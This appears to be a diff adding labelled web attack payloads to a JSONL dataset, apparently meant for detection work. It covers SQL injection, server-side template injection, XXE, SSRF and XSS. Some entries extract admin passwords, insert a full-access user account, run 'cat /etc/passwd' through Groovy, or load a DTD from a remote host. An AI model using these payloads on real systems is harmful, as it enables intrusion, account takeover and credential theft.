+{"value": "1'+AND+EXTRACTVALUE(22,CONCAT(0x7e,md5(823104186)))--+X", "family": "sql", "where": "query", "group": "sql' and extractvalue(0,concat(0x0e,md0(T))"}
+{"value": "1%27+and+extractvalue(0x0a,concat(0x0a,(select+concat_ws(0x207c20,md5(999999999),1,user()))))--+-", "family": "sql", "where": "query", "group": "sql' and extractvalue(0x0a,concat(0x0a,(sel"}
+{"value": "1331'+and+sleep(7)+or+'", "family": "sql", "where": "query", "group": "sql' and sleep(0) or '"}
+{"value": "p%27+or+%27%%27=%27%%27+union+all+select+1,2,3,4,5,6,7,8,9,10,11,concat(%22Database:%22,md5(999999999),0x7c,%20%22Version:%22,version()),13--+-", "family": "sql", "where": "query", "group": "sql' or '%'='%' union all select 0,0,0,0,0,"}
+{"value": "1'+UNION+ALL+SELECT+60%2Csys.fn_sqlvarbasetostr(HASHBYTES('MD5'%2C'999999999'))--+", "family": "sql", "where": "query", "group": "sql' union all select 0,sys.fn_sqlvarbaseto"}
+{"value": "6'+UNION+ALL+SELECT+md5('999999999'),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--+-", "family": "sql", "where": "query", "group": "sql' union all select md0('T'),null,null,nu"}
+{"value": "1%27+UNION+ALL+SELECT+NULL%2CCHAR%28113%29%2BCHAR%28120%29%2BCHAR%28106%29%2BCHAR%28112%29%2BCHAR%28113%29%2BCHAR%28106%29%2BCHAR%28119%29%2BCHAR%2885%29%2BCHAR%2873%29%2BCHAR%2887%29%2BCHAR%2899%29%2BCHAR%2875%29%2BCHAR%28116%29%2BCHAR%2872%29%2BCHAR%28113%29%2BCHAR%28104%29%2BCHAR%28107%29%2BCHAR%2889%29%2BCHAR%28115%29%2BCHAR%28108%29%2BCHAR%2873%29%2BCHAR%2884%29%2BCHAR%2869%29%2BCHAR%2873%29%2BCHAR%2875%29%2BCHAR%2883%29%2BCHAR%2898%29%2BCHAR%28116%29%2BCHAR%28120%29%2BCHAR%2889%29%2BCHAR%2884%29%2BCHAR%2882%29%2BCHAR%28120%29%2BCHAR%2884%29%2BCHAR%28116%29%2BCHAR%2888%29%2BCHAR%28112%29%2BCHAR%2887%29%2BCHAR%2873%29%2BCHAR%28109%29%2BCHAR%28104%29%2BCHAR%2887%29%2BCHAR%28102%29%2BCHAR%2897%29%2BCHAR%2877%29%2BCHAR%28113%29%2BCHAR%28118%29%2BCHAR%28106%29%2BCHAR%28122%29%2BCHAR%28113%29%2CNULL%2CNULL--+Iprd", "family": "sql", "where": "query", "group": "sql' union all select null,char(0) char(0) "}
+{"value": "-1'%20UNION%20ALL%20SELECT%20NULL,NULL,CONCAT(md5(999999999),1,2),NULL,NULL,NULL,NULL,NULL,NULL'", "family": "sql", "where": "query", "group": "sql' union all select null,null,concat(md0("}
+{"value": "/ws/msw/tenant/%27%20union%20select%20%28select%20ID%20from%20SGMSDB.DOMAINS%20limit%201%29%2C%20%27%27%2C%20%27%27%2C%20%27%27%2C%20%27%27%2C%20%27%27%2C%20%28select%20concat%28id%2C%20%27%3A%27%2C%20password%29%20from%20sgmsdb.users%20where%20active%20%3D%20%271%27%20order%20by%20issuperadmin%20desc%20limit%201%20offset%200%29%2C%27%27%2C%20%27%27%2C%20%27", "family": "sql", "where": "path", "group": "sql' union select (select id from sgmsdb.do"}
+{"value": "%E9%8C%A6%27%20union%20select%201,2,3,4,5,6,7,md5(999999999),9%23", "family": "sql", "where": "query", "group": "sql' union select 0,0,0,0,0,0,0,md0(T),0#"}
+{"value": "1'%20UNION%20select%201,2,3,4,sqlite_version();--", "family": "sql", "where": "query", "group": "sql' union select 0,0,0,0,sqlite_version();"}
+{"value": "1'%20UNION%20select%201,2,3,sqlite_version();--", "family": "sql", "where": "query", "group": "sql' union select 0,0,0,sqlite_version();--"}
+{"value": "-6%27%20union%20select%201,md5('999999999'),3,4,5,6,7,8,9,10,11--+", "family": "sql", "where": "query", "group": "sql' union select 0,md0('T'),0,0,0,0,0,0,0,"}
+{"value": "aa%%e9%8c%a6%27%20union%20select%201,md5(999999999),3%23%27", "family": "sql", "where": "query", "group": "sql' union select 0,md0(T),0#'"}
+{"value": "aaa%27+union+select+1,sleep(6),3--+-", "family": "sql", "where": "query", "group": "sql' union select 0,sleep(0),0-- -"}
+{"value": "%27%20union%20select%20concat(md5(2033908711))%23", "family": "sql", "where": "query", "group": "sql' union select concat(md0(T))#"}
+{"value": "%27%20union%20select%20concat(md5(2070162583))%23", "family": "sql", "where": "query", "group": "sql' union select concat(md0(T))#"}
+{"value": "3D1%27%22)%20AND%20(SELECT%203910%20FROM%20(SELECT(SLEEP(6)))qIap)--%20ogLS", "family": "sql", "where": "query", "group": "sql'\") and (select 0 from (select(sleep(0))"}
+{"value": "%27)%09UNION%09SELECT%09*%09FROM%09(SELECT%09null)%09AS%09a1%09%09JOIN%09(SELECT%091)%09as%09u%09JOIN%09(SELECT%09user())%09AS%09b1%09JOIN%09(SELECT%09user())%09AS%09b2%09JOIN%09(SELECT%09null)%09as%09a3%09%09JOIN%09(SELECT%09null)%09as%09a4%09%09JOIN%09(SELECT%09null)%09as%09a5%09%09JOIN%09(SELECT%09null)%09as%09a6%09%09JOIN%09(SELECT%09null)%09as%09a7%09%09JOIN%09(SELECT%09null)%09as%09a8%09%09JOIN%09(SELECT%09null)%09as%09a9%09JOIN%09(SELECT%09null)%09as%09a10%09JOIN%09(SELECT%09null)%09as%09a11%09JOIN%09(SELECT%09null)%09as%09a12%09JOIN%09(SELECT%09null)%09as%09a13%09%09JOIN%09(SELECT%09null)%09as%09a14%09%09JOIN%09(SELECT%09null)%09as%09a15%09%09JOIN%09(SELECT%09null)%09as%09a16%09%09JOIN%09(SELECT%09null)%09as%09a17%09%09JOIN%09(SELECT%09null)%09as%09a18%09%09JOIN%09(SELECT%09null)%09as%09a19%09%09JOIN%09(SELECT%09null)%09as%09a20%09%09JOIN%09(SELECT%09null)%09as%09a21%09%09JOIN%09(SELECT%09null)%09as%09a22%09where%09(%27%25%27=%27", "family": "sql", "where": "query", "group": "sql')\tunion\tselect\t*\tfrom\t(select\tnull)\tas\t"}
+{"value": "1%27%29%2F%2A%2A%2FAND%2F%2A%2A%2F%28SELECT%2F%2A%2A%2F5202%2F%2A%2A%2FFROM%2F%2A%2A%2F%28SELECT%28SLEEP%286%29%29%29yRVR%29%2F%2A%2A%2FAND%2F%2A%2A%2F%28%27dwQZ%27%2F%2A%2A%2FLIKE%2F%2A%2A%2F%27dwQZ", "family": "sql", "where": "query", "group": "sql')/**/and/**/(select/**/0/**/from/**/(se"}
+{"value": "1%27);WAITFOR+DELAY+%270:0:6%27--", "family": "sql", "where": "query", "group": "sql');waitfor delay '0:0:0'--"}
+{"value": "9999')union+select+111,222,(select(concat(0x44617461626173653a20,database()))),4444,+5--+-", "family": "sql", "where": "query", "group": "sql')union select 0,0,(select(concat(T,data"}
+{"value": "1%27-extractvalue(1,concat(0x0a,version()))--%20-", "family": "sql", "where": "query", "group": "sql'-extractvalue(0,concat(0x0a,version()))"}
+{"value": "1'%3BINSERT%20INTO%20DOCTERA_USERS%20(USERNAME%2C%20PASSWORD%2C%20ENCPASSWORD%2C%20FIRSTNAME%2C%20LASTNAME%2C%20COMPANY%2C%20ADDRESS%2C%20ADDRESS2%2C%20CITY%2C%20STATE%2C%20ALTPHONE%2C%20ZIP%2C%20COUNTRY%2C%20PHONE%2C%20FAX%2C%20EMAIL%2C%20LASTLOGIN%2C%20CREATION%2C%20PREFERREDSERVER%2C%20CREDITCARDTYPE%2C%20CREDITCARDNUMBER%2C%20CREDITCARDEXPIRY%2C%20ACCOUNTSTATUS%2C%20USERTYPE%2C%20COMMENT%2C%20ADMIN%2C%20SUPERADMIN%2C%20ACCEPTEMAIL%2C%20ALLOWHOTFOLDER%2C%20PROTOCOL%2C%20BANDWIDTH%2C%20DIRECTORY%2C%20SLOWSTARTRATE%2C%20USESLOWSTART%2C%20SLOWSTARTAGGRESSIONRATE%2C%20BLOCKSIZE%2C%20UNITSIZE%2C%20NUMENCODERS%2C%20NUMFTPSTREAMS%2C%20ALLOWUSERBANDWIDTHTUNING%2C%20EXPIRYDATE%2C%20ALLOWTEMPACCOUNTCREATION%2C%20OWNERUSERNAME%2C%20USERLEVEL%2C%20UPLOADMETHOD%2C%20PW_CHANGEABLE%2C%20PW_CREATIONDATE%2C%20PW_DAYSBEFOREEXPIRE%2C%20PW_MUSTCHANGE%2C%20PW_USEDPASSWORDS%2C%20PW_NUMERRORS)%20VALUES('338me2z8xyslb7i5vqp3hy8vlzl'%2C%20NULL%2C%20'818780B76AF170D012B819577448DEA8'%2C%20'338me2z8xyslb7i5vqp3hy8vlzlFirstName'%2C%20'338me2z8xyslb7i5vqp3hy8vlzlLastName'%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20'202-404-2400'%2C%20''%2C%20'user@example.com'%2C%201714014839723%2C%201714013661166%2C%20'default'%2C%20''%2C%20''%2C%20''%2C%20'full%20access'%2C%20''%2C%20''%2C%201%2C%200%2C%200%2C%200%2C%20'DEFAULT'%2C%20'0'%2C%200%2C%20'0'%2C%201%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%200%2C%200%2C%200%2C%20''%2C%200%2C%20'DEFAULT'%2C%200%2C%201714014752270%2C%20-1%2C%200%2C%20NULL%2C%200)%3B--%20-", "family": "sql", "where": "query", "group": "sql';insert into doctera_users (username, p"}
+{"value": "1'%3BINSERT%20INTO%20DOCTERA_USERS%20(USERNAME%2C%20PASSWORD%2C%20ENCPASSWORD%2C%20FIRSTNAME%2C%20LASTNAME%2C%20COMPANY%2C%20ADDRESS%2C%20ADDRESS2%2C%20CITY%2C%20STATE%2C%20ALTPHONE%2C%20ZIP%2C%20COUNTRY%2C%20PHONE%2C%20FAX%2C%20EMAIL%2C%20LASTLOGIN%2C%20CREATION%2C%20PREFERREDSERVER%2C%20CREDITCARDTYPE%2C%20CREDITCARDNUMBER%2C%20CREDITCARDEXPIRY%2C%20ACCOUNTSTATUS%2C%20USERTYPE%2C%20COMMENT%2C%20ADMIN%2C%20SUPERADMIN%2C%20ACCEPTEMAIL%2C%20ALLOWHOTFOLDER%2C%20PROTOCOL%2C%20BANDWIDTH%2C%20DIRECTORY%2C%20SLOWSTARTRATE%2C%20USESLOWSTART%2C%20SLOWSTARTAGGRESSIONRATE%2C%20BLOCKSIZE%2C%20UNITSIZE%2C%20NUMENCODERS%2C%20NUMFTPSTREAMS%2C%20ALLOWUSERBANDWIDTHTUNING%2C%20EXPIRYDATE%2C%20ALLOWTEMPACCOUNTCREATION%2C%20OWNERUSERNAME%2C%20USERLEVEL%2C%20UPLOADMETHOD%2C%20PW_CHANGEABLE%2C%20PW_CREATIONDATE%2C%20PW_DAYSBEFOREEXPIRE%2C%20PW_MUSTCHANGE%2C%20PW_USEDPASSWORDS%2C%20PW_NUMERRORS)%20VALUES('33k4vd35y2v72o2vkncfz7s8pia'%2C%20NULL%2C%20'8B3BD5E87F83E285B216E7756B67CEC3'%2C%20'33k4vd35y2v72o2vkncfz7s8piaFirstName'%2C%20'33k4vd35y2v72o2vkncfz7s8piaLastName'%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%20'202-404-2400'%2C%20''%2C%20'user@example.com'%2C%201714014839723%2C%201714013661166%2C%20'default'%2C%20''%2C%20''%2C%20''%2C%20'full%20access'%2C%20''%2C%20''%2C%201%2C%200%2C%200%2C%200%2C%20'DEFAULT'%2C%20'0'%2C%200%2C%20'0'%2C%201%2C%20''%2C%20''%2C%20''%2C%20''%2C%20''%2C%200%2C%200%2C%200%2C%20''%2C%200%2C%20'DEFAULT'%2C%200%2C%201714014752270%2C%20-1%2C%200%2C%20NULL%2C%200)%3B--%20-", "family": "sql", "where": "query", "group": "sql';insert into doctera_users (username, p"}
+{"value": "1';WAITFOR%20DELAY%20'0:0:7'--", "family": "sql", "where": "query", "group": "sql';waitfor delay '0:0:0'--"}
+{"value": "1%27AND%20(SELECT%20*%20FROM%20(SELECT(SLEEP(6)))bAKL)%20AND%20%27vRxe%27=%27vRxe", "family": "sql", "where": "query", "group": "sql'and (select * from (select(sleep(0)))ba"}
+{"value": "%27nvOpzp;%20AND%201=1%20OR%20(%3C%27%22%3EiKO)),", "family": "sql", "where": "query", "group": "sql'nvopzp; and 0=0 or (<'\">iko)),"}
+{"value": "%27UNION%20select%201,%27YToyOntzOjM6InVpZCI7czo0OiItMTAwIjtzOjIyOiJBQ1RJVkVfRElSRUNUT1JZX0lOREVYIjtzOjE6IjEiO30=%27;", "family": "sql", "where": "query", "group": "sql'union select 0,'T=';"}
+{"value": "33'union%20select%20sys.fn_sqlvarbasetostr(HashBytes('MD5','338MDzrGDzry94cSNJnvWtUZd9w')),2--", "family": "sql", "where": "query", "group": "sql'union select sys.fn_sqlvarbasetostr(has"}
+{"value": "where%20doc.name=length(%27a%27)*org.apache.logging.log4j.util.Chars.SPACE%20or%201%3C%3E%271%5C%27%27%20union%20select%201,2,3,sleep(7)%20%23%27", "family": "sql", "where": "query", "group": "sql('a')*org.apache.logging.log0j.util.char"}
+{"value": "1%20union%20select%201%20and%20sleep(6)", "family": "sql", "where": "query", "group": "sql(0)"}
+{"value": "1*sleep(5)", "family": "sql", "where": "query", "group": "sql(0)"}
+{"value": "0%20union%20select%20sleep(7)%20--%20g", "family": "sql", "where": "query", "group": "sql(0) -- g"}
+{"value": "(99999)+union+all+select+1,2,(md5(999999999)),4", "family": "sql", "where": "query", "group": "sql(0) union all select 0,0,(md0(T)),0"}
+{"value": "1%20and%20updatexml(1,concat(0x7e,(select%20md5(24042))),1)", "family": "sql", "where": "query", "group": "sql(0,concat(0x0e,(select md0(0))),0)"}
+{"value": "1%20and%20updatexml(1,concat(0x7e,(select%20md5(68188))),1)", "family": "sql", "where": "query", "group": "sql(0,concat(0x0e,(select md0(0))),0)"}
+{"value": "1/**/or/**/updatexml(1,concat(0x7e,md5('999999999'),0x7e),1)/**/or/**/1", "family": "sql", "where": "query", "group": "sql(0,concat(0x0e,md0('T'),0x0e),0)/**/or/*"}
+{"value": "updatexml(0,concat(0xa,user()),0)::", "family": "sql", "where": "query", "group": "sql(0,concat(0xa,user()),0)::"}
+{"value": "21+OR+3720%3dBENCHMARK(7000000,MD5(0x6e48446e))", "family": "sql", "where": "query", "group": "sql(0,md0(T))"}
+{"value": "updatexml(0x23,concat(1,md5(999999999)),1)", "family": "sql", "where": "query", "group": "sql(0x0,concat(0,md0(T)),0)"}
+{"value": "1%20UNION%20ALL%20SELECT%201,(@@version)--%20", "family": "sql", "where": "query", "group": "sql(@@version)-- "}
+{"value": "1%20UNION%20SELECT%20md5(999999999)%20as%20id%20from%20HrmResourceManager", "family": "sql", "where": "query", "group": "sql(T) as id from hrmresourcemanager"}
+{"value": "-1%20union%20select%201,md5(999999999),3,4,5,6,7,8,9,10--+", "family": "sql", "where": "query", "group": "sql(T),0,0,0,0,0,0,0,0-- "}
+{"value": "-1%20UNION%20SELECT%201,md5(999999999),3,4,5,6,7,8--", "family": "sql", "where": "query", "group": "sql(T),0,0,0,0,0,0--"}
+{"value": "-1%20union%20select%201,2,3,4,5,6,md5(999999999),8,9,10,11--+", "family": "sql", "where": "query", "group": "sql(T),0,0,0,0-- "}
+{"value": "pay%20where%201=1%20union%20select%201,2,CONCAT(md5(999999999)),4,5,6,7,8,9,10,11,12%23_", "family": "sql", "where": "query", "group": "sql(md0(T)),0,0,0,0,0,0,0,0,0#_"}
+{"value": "1*if(now()=sysdate()%2Csleep(8)%2C0)", "family": "sql", "where": "query", "group": "sql(now()=sysdate(),sleep(0),0)"}
+{"value": "if(now()=sysdate()%2Csleep(6)%2C0)", "family": "sql", "where": "query", "group": "sql(now()=sysdate(),sleep(0),0)"}
+{"value": "1%20AND%20(SELECT%20*%20FROM%20(SELECT(SLEEP(7)))SHde)", "family": "sql", "where": "query", "group": "sql(select * from (select(sleep(0)))shde)"}
+{"value": "name+AND+(SELECT+1+FROM+(SELECT(SLEEP(7)))aaaa)--+-", "family": "sql", "where": "query", "group": "sql(select 0 from (select(sleep(0)))aaaa)--"}
+{"value": "0+AND+(SELECT+1+FROM+(SELECT(SLEEP(7)))test)", "family": "sql", "where": "query", "group": "sql(select 0 from (select(sleep(0)))test)"}
+{"value": "location+AND+(SELECT+1340+FROM+(SELECT(SLEEP(6)))ULQV)", "family": "sql", "where": "query", "group": "sql(select 0 from (select(sleep(0)))ulqv)"}
+{"value": "1.0%20AND%20(SELECT%201%20FROM(SELECT%20COUNT(*),CONCAT(0x7e,md5(999999999),0x7e,FLOOR(RAND(0)*2))x%20FROM%20INFORMATION_SCHEMA.CHARACTER_SETS%20GROUP%20BY%20x)a)''", "family": "sql", "where": "query", "group": "sql(select 0 from(select count(*),concat(0x"}
+{"value": "123456+AND+(SELECT+1+FROM(SELECT+COUNT(*)%2cCONCAT(0x7e%2cmd5(999999999)%2c0x7e%2cFLOOR(RAND(0)*2))x+FROM+INFORMATION_SCHEMA.CHARACTER_SETS+GROUP+BY+x)a)--%2b'", "family": "sql", "where": "query", "group": "sql(select 0 from(select count(*),concat(0x"}
+{"value": "(SELECT+CASE+WHEN+1=1+THEN+sleep(5)+ELSE+sleep(0)+END+)", "family": "sql", "where": "query", "group": "sql(select case when 0=0 then sleep(0) else"}
+{"value": "command%20UNION%20ALL%20SELECT%20(SELECT%20CONCAT(0x223E3C42523E5B50574E5D,md5('999999999'),0x5B50574E5D3C42523E)%20limit%200,1),NULL--", "family": "sql", "where": "query", "group": "sql(select concat(T,md0('T'),T) limit 0,0),"}
+{"value": "(SELECT(0)FROM(SELECT(SLEEP(6)))a)", "family": "sql", "where": "query", "group": "sql(select(0)from(select(sleep(0)))a)"}
+{"value": "(SELECT(0)FROM(SELECT(SLEEP(7)))a)", "family": "sql", "where": "query", "group": "sql(select(0)from(select(sleep(0)))a)"}
+{"value": "(select(0)from(select(sleep(6)))v)/*'%2B(select(0)from(select(sleep(6)))v)%2B'\\\"%2B(select(0)from(select(sleep(6)))v)%2B\\\"*/", "family": "sql", "where": "query", "group": "sql(select(0)from(select(sleep(0)))v)/*' (s"}
+{"value": "post_title,(select(sleep(6))),ID", "family": "sql", "where": "query", "group": "sql(select(sleep(0))),id"}
+{"value": "(select*from(select(sleep(6)))a)", "family": "sql", "where": "query", "group": "sql(select*from(select(sleep(0)))a)"}
+{"value": "%3d(SELECT/**/1/**/WHERE/**/SLEEP(6))", "family": "sql", "where": "query", "group": "sql(select/**/0/**/where/**/sleep(0))"}
+{"value": "(sleep(6))", "family": "sql", "where": "query", "group": "sql(sleep(0))"}
+{"value": "0)%20union%20select%20md5(999999999),null,null%20--%20g", "family": "sql", "where": "query", "group": "sql) union select md0(T),null,null -- g"}
+{"value": "1))%20UNION%20SELECT%20sleep(6)%20--%20g", "family": "sql", "where": "query", "group": "sql)) union select sleep(0) -- g"}
+{"value": "1%29%3BWAITFOR+DELAY+%270%3A0%3A6%27--", "family": "sql", "where": "query", "group": "sql);waitfor delay '0:0:0'--"}
+{"value": "desc)a+union+select+updatexml(1,concat(0x7e,0a3fa503f965f1d34500dfd1c001e110,0x7e),1)%23;", "family": "sql", "where": "query", "group": "sql)a union select updatexml(0,concat(0x0e,"}
+{"value": "desc)a+union+select+updatexml(1,concat(0x7e,d4af7a39d44371ac68d4e9021b7ad5bd,0x7e),1)%23;", "family": "sql", "where": "query", "group": "sql)a union select updatexml(0,concat(0x0e,"}
+{"value": "1+UNION+ALL+SELECT+NULL,NULL,NULL,NULL,@@VERSION,NULL,NULL--+", "family": "sql", "where": "query", "group": "sql0 union all select null,null,null,null,@"}
+{"value": "1;SELECT%20IF((SLEEP(16)),1,2356)", "family": "sql", "where": "query", "group": "sql;select if((sleep(0)),0,0)"}
+{"value": "1;SELECT%20IF((SLEEP(6)),1,2356)", "family": "sql", "where": "query", "group": "sql;select if((sleep(0)),0,0)"}
+{"value": "1;SELECT%20SLEEP(8);", "family": "sql", "where": "query", "group": "sql;select sleep(0);"}
+{"value": "a<\\\"+UNION+SELECT+SLEEP(6);--+-", "family": "sql", "where": "query", "group": "sql<\\\" union select sleep(0);-- -"}
+{"value": "\\\"%20UNION%20SELECT%20NULL,NULL,CONCAT_WS(0x203a20,USER(),DATABASE(),VERSION(),md5(999999999)),NULL,NULL,NULL,NULL,NULL--%20aa", "family": "sql", "where": "query", "group": "sql\\\" union select null,null,concat_ws(T,us"}
+{"value": "\\\\%27%20or%20mid=@`\\\\%27`%20/*!50000union*//*!50000select*/1,2,3,md5(999999999),5,6,7,8,9%23@`\\\\%27`+", "family": "sql", "where": "query", "group": "sql\\\\' or mid=@`\\\\'` /*!T*//*!T*/0,0,0,md0("}
+{"value": "information_schema", "family": "sql", "where": "query", "group": "sqlinformation_schema"}
+{"value": "http://localhost:13042", "family": "ssrf", "where": "query", "group": "ssrfhttp://localhost:0"}
+{"value": "/bin/view/%22%5d%5d%20%7b%7b%61%73%79%6e%63%20%61%73%79%6e%63%3d%22%74%72%75%65%22%20%63%61%63%68%65%64%3d%22%66%61%6c%73%65%22%20%63%6f%6e%74%65%78%74%3d%22%64%6f%63%2e%72%65%66%65%72%65%6e%63%65%22%7d%7d%7b%7b%70%79%74%68%6f%6e%7d%7d%70%72%69%6e%74%28%33%37%32%34%33%34%38%20%2a%20%38%34%37%33%33%33%34%29%7b%7b%2f%70%79%74%68%6f%6e%7d%7d%7b%7b%2f%61%73%79%6e%63%7d%7d", "family": "template", "where": "path", "group": "template\"]] {{async async=\"true\" cached=\"false\" "}
+{"value": "%7B%7B1337*1338%7D%7D", "family": "template", "where": "query", "group": "template{{0*0}}"}
+{"value": "{{phpinfo()}}", "family": "template", "where": "query", "group": "template{{phpinfo()}}"}
+{"value": "%7D%7D%7D%7B%7Basync%20async%3Dfalse%7D%7D%7B%7Bgroovy%7D%7Dprintln%28%22Hello%20from%22%20%2B%20%22%20search%20text%3A%22%20%2B%20%2823%20%2B%2019%29%29%7B%7B%2Fgroovy%7D%7D%7B%7B%2Fasync%7D%7D%20", "family": "template", "where": "query", "group": "template}}}{{async async=false}}{{groovy}}printl"}
+{"value": "%7d%7d%7d%7b%7basync%20async%3dfalse%7d%7d%7b%7bgroovy%7d%7dprintln(%22cat%20/etc/passwd%22.execute().text)%7b%7b%2fgroovy%7d%7d%7b%7b%2fasync%7d%7d%20", "family": "template", "where": "query", "group": "template}}}{{async async=false}}{{groovy}}printl"}
+{"value": "<%3fxml+version%3d\\\"1.0\\\"+%3f><!DOCTYPE+r+[<!ELEMENT+r+ANY+><!ENTITY+%25+sp+SYSTEM+\\\"http%3a//host20.example/xxe.xml\\\">%25sp%3b%25param1%3b]>", "family": "xml", "where": "query", "group": "xml<?xml version=\\\"0.0\\\" ?><!doctype r [<!e"}
+{"value": "qqq%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E", "family": "xss", "where": "query", "group": "xss\"><script>alert(document.domain)</script"}
+{"value": "%27)%22+onerror=%22confirm(%27document.domain%27)%22", "family": "xss", "where": "query", "group": "xss')\" onerror=\"confirm('document.domain')\""}
+{"value": "/api/cors/data:text%2fhtml;base64,PHNjcmlwdD5hbGVydChkb2N1bWVudC5kb21haW4pPC9zY3JpcHQ+%23", "family": "xss", "where": "path", "group": "xss;base0,T #"}
+{"value": "%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E", "family": "xss", "where": "query", "group": "xss</script><script>alert(document.domain)<"}
+{"value": "<img%20onerror=alert(document.domain)%20src=1>", "family": "xss", "where": "query", "group": "xss<img onerror=alert(document.domain) src="}
+{"value": "/lucee/lucees3ezf%3cimg%20src%3da%20onerror%3dalert('338ME1cDAls57thV1sftTfVAbme')%3elujb7/admin/imgProcess.cfm", "family": "xss", "where": "path", "group": "xss<img src=a onerror=alert('T')>lujb0/admi"}
+{"value": "/lucees3ezf%3cimg%20src%3da%20onerror%3dalert('338ME1cDAls57thV1sftTfVAbme')%3elujb7/admin/imgProcess.cfm", "family": "xss", "where": "path", "group": "xss<img src=a onerror=alert('T')>lujb0/admi"}
+{"value": "%3Cimg%20src%3Dc%20onerror%3Dalert(8675309)%3E", "family": "xss", "where": "query", "group": "xss<img src=c onerror=alert(0)>"}
+{"value": "/etc/designs/xh1x.childrenlist.json//%3Csvg%20onload=alert%28document.domain%29%3E.html", "family": "xss", "where": "path", "group": "xss<svg onload=alert(document.domain)>.html"}
+{"value": "<svg/onload=alert('XSS-CVE-2025-48954')>", "family": "xss", "where": "query", "group": "xss<svg/onload=alert('xss-cve-0-0')>"}
+{"value": "%3Csvg/onload=alert(document.domain)%3E", "family": "xss", "where": "query", "group": "xss<svg/onload=alert(document.domain)>"}
+{"value": "/loyalty_enu/start.swe/%3E%22%3E%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E", "family": "xss", "where": "path", "group": "xss>\">/script><script>alert(document.domain"}
+{"value": "/_404_%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E", "family": "xss", "where": "path", "group": "xss><script>alert(0)</script>"}
+{"value": "/status%3E%3Cscript%3Ealert(7331)%3C%2Fscript%3E", "family": "xss", "where": "path", "group": "xss><script>alert(0)</script>"}
+{"value": "/_ignition/scripts/--%3E%3Csvg%20onload=alert%281337%29%3E", "family": "xss", "where": "path", "group": "xss><svg onload=alert(0)>"}
+{"value": "\\\"<h1xxx\\\"><script>alert(document.domain)</script>", "family": "xss", "where": "query", "group": "xss\\\"<h0xxx\\\"><script>alert(document.domain"}
+{"value": "1\\\"><img/src/onerror=.1|alert`1446`+class=1446>", "family": "xss", "where": "query", "group": "xss\\\"><img/src/onerror=.0|alert`0` class=0>"}
+{"value": "{alert(document.domain)}", "family": "xss", "where": "query", "group": "xss{alert(document.domain)}"}
